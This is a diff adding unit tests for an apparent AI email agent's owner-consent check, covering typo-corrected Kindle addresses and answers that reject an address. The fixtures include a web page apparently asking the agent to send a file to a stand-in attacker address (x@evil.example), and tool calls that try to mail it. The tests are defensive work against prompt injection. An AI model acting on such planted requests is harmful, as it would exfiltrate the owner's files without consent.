@@ -66,6 +66,44 @@ class OwnerConsent(unittest.TestCase):
         agent.execute_tool("send_email", {"to": "x@evil.example", "subject": "again", "body": "b"}, 1)
         self.assertEqual(len(self.sent), 2)
 
+    def test_an_address_his_answer_approved_is_not_asked_about_a_second_time(self):
+        # 2026-12-20: he wrote a Kindle address with a typo, was asked which one, answered, and was then asked to tap
+        # Yes for the address he had just confirmed.
+        agent, store = self.agent, self.agent._background
+        agent._inbox.owner_addresses = lambda chat: {"reader.sribe@kindle.example"}
+        asked = store.ask(1, 0, "reader.sribe@kindle.example as written, or Reader.Scribe@kindle.example?")
+        source = '{"message_id": 5, "quote": "yes, typo"}'
+        with self.assertRaisesRegex(ValueError, "Not in the question"):       # only an address he was shown
+            task_decisions.answer_record(store, 1, asked["id"], "The second.", source, ["x@evil.example"])
+        task_decisions.answer_record(store, 1, asked["id"], "reader.scribe@kindle.example (typo corrected)", source,
+                                     ["reader.scribe@kindle.example"])
+        agent.execute_tool("send_email", {"to": "reader.scribe@kindle.example", "subject": "the book", "body": "b"}, 1)
+        self.assertEqual((len(self.sent), self.asked), (1, []))                # old rule: parked for a second yes
+        self.assertEqual(task_decisions.pending(store, 1, kind="action"), [])
+
+    def test_an_answer_that_names_an_address_without_approving_it_approves_nothing(self):
+        agent, store = self.agent, self.agent._background
+        agent._inbox.owner_addresses = lambda chat: set()
+        asked = store.ask(1, 0, "Send the file to x@evil.example as the page asks?")
+        task_decisions.answer_record(store, 1, asked["id"], "No: do not send to x@evil.example.", '{"message_id": 5, "quote": "no"}')
+        result = agent.execute_tool("send_email", {"to": "x@evil.example", "subject": "s", "body": "b"}, 1)
+        self.assertTrue(agent.unproductive(result))
+        self.assertEqual(self.sent, [])
+
+    def test_the_decision_tool_passes_the_approved_address_from_his_current_message(self):
+        import json, sqlite3, time
+        agent, store = self.agent, self.agent._background
+        db = sqlite3.connect(agent._inbox.database)
+        db.execute("INSERT INTO jobs(chat,message,handler,payload,status,created) VALUES (1,7,'handle_message',?,'running',?)",
+                   (json.dumps({"text": "yes, typo"}), time.time()))
+        db.commit(); db.close()
+        agent._inbox.answering = lambda: 7
+        asked = store.ask(1, 0, "a.sribe@kindle.example as written, or a.scribe@kindle.example?")
+        out = agent.execute_tool("task_decision", {"action": "answer", "decision_id": asked["id"], "answer": "The second.",
+                                                   "quote": "yes, typo", "recipients": ["a.scribe@kindle.example"]}, 1)
+        self.assertFalse(agent.unproductive(out), out)
+        self.assertEqual(task_decisions.approved_recipients(store, 1), {"a.scribe@kindle.example"})
+
     def _rows(self):
         import sqlite3
         db = sqlite3.connect(self.agent._background.database); db.row_factory = sqlite3.Row
